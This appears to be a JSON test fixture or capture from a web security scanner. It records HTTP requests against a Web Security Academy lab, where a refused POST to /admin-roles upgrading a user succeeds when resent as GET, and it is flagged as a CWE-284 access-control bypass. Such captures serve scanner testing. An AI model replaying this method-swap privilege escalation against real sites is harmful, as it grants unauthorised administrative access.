@@ -1,0 +1,149 @@
+{
+ "key": "vac-method-based",
+ "family": "vertical_access_control",
+ "captured_at": "2026-12-14T21:18:24+0700",
+ "ca": [
+  {
+   "id": "post_bi_tu_choi_roi_get_duoc_nhan",
+   "loai": "seq",
+   "mong_doi": [
+    "Access control bypass confirmed by a refused control request"
+   ],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "POST",
+      "url": "https://0aa6003604a8145780e071a300b80028.web-security-academy.net/admin-roles",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Content-Length": "30",
+       "Content-Type": "application/x-www-form-urlencoded",
+       "Host": "0aa6003604a8145780e071a300b80028.web-security-academy.net"
+      },
+      "body": "username=wiener&action=upgrade"
+     },
+     "response": {
+      "status_code": 401,
+      "length": 14,
+      "location": null
+     }
+    },
+    {
+     "request": {
+      "method": "GET",
+      "url": "https://0aa6003604a8145780e071a300b80028.web-security-academy.net/admin-roles?username=wiener&action=upgrade",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Host": "0aa6003604a8145780e071a300b80028.web-security-academy.net"
+      },
+      "body": null
+     },
+     "response": {
+      "status_code": 302,
+      "length": 0,
+      "location": "/admin"
+     }
+    }
+   ],
+   "findings": [
+    {
+     "weakness": "Access control bypass confirmed by a refused control request",
+     "cwe": "CWE-284",
+     "severity": "high",
+     "confidence": 0.8
+    }
+   ]
+  },
+  {
+   "id": "post_bi_tu_choi",
+   "loai": "tx",
+   "mong_doi": [],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "POST",
+      "url": "https://0aa6003604a8145780e071a300b80028.web-security-academy.net/admin-roles",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Content-Length": "30",
+       "Content-Type": "application/x-www-form-urlencoded",
+       "Host": "0aa6003604a8145780e071a300b80028.web-security-academy.net"
+      },
+      "body": "username=wiener&action=upgrade"
+     },
+     "response": {
+      "status_code": 401,
+      "length": 14,
+      "location": null
+     }
+    }
+   ],
+   "findings": []
+  },
+  {
+   "id": "hai_request_cua_quan_tri_vien",
+   "loai": "seq",
+   "mong_doi": [],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "GET",
+      "url": "https://0aa6003604a8145780e071a300b80028.web-security-academy.net/admin",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Host": "0aa6003604a8145780e071a300b80028.web-security-academy.net"
+      },
+      "body": null
+     },
+     "response": {
+      "status_code": 200,
+      "length": 6539,
+      "location": null
+     }
+    },
+    {
+     "request": {
+      "method": "POST",
+      "url": "https://0aa6003604a8145780e071a300b80028.web-security-academy.net/admin-roles",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+       "Connection": "keep-alive",
+       "Cookie": "session=[che]",
+       "Content-Length": "30",
+       "Content-Type": "application/x-www-form-urlencoded",
+       "Host": "0aa6003604a8145780e071a300b80028.web-security-academy.net"
+      },
+      "body": "username=carlos&action=upgrade"
+     },
+     "response": {
+      "status_code": 302,
+      "length": 0,
+      "location": "/admin"
+     }
+    }
+   ],
+   "findings": []
+  }
+ ]
+}
